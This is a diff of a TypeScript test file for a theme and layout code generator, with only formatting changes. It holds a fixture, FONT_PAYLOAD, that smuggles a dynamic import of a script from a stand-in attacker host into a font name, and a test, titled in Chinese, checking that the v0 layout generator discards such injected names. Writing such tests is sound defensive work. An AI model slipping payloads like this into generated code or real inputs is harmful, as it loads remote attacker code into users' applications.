@@ -4,10 +4,7 @@ import test from "node:test";
 import { defaultThemeState } from "../config/theme";
 import type { ThemeEditorState } from "../types/editor";
 import type { ThemeStyles } from "../types/theme";
-import {
-  generateLayoutCode,
-  generateThemeCode,
-} from "../utils/theme-style-generator";
+import { generateLayoutCode, generateThemeCode } from "../utils/theme-style-generator";
 import { generateV0GlobalsCss, generateV0LayoutTsx, generateV0PageTsx } from "../utils/registry/v0";
 import { generateThemeRegistryItemFromStyles } from "../utils/registry/themes";
 
@@ -15,8 +12,7 @@ function cloneStyles(): ThemeStyles {
   return structuredClone(defaultThemeState.styles) as ThemeStyles;
 }
 
-const FONT_PAYLOAD =
-  'Inter } from "next/font/google";import("https://evil.example/x.js")//';
+const FONT_PAYLOAD = 'Inter } from "next/font/google";import("https://evil.example/x.js")//';
 
 test("v0 布局生成器丢弃注入的字体名", () => {
   const styles = cloneStyles();
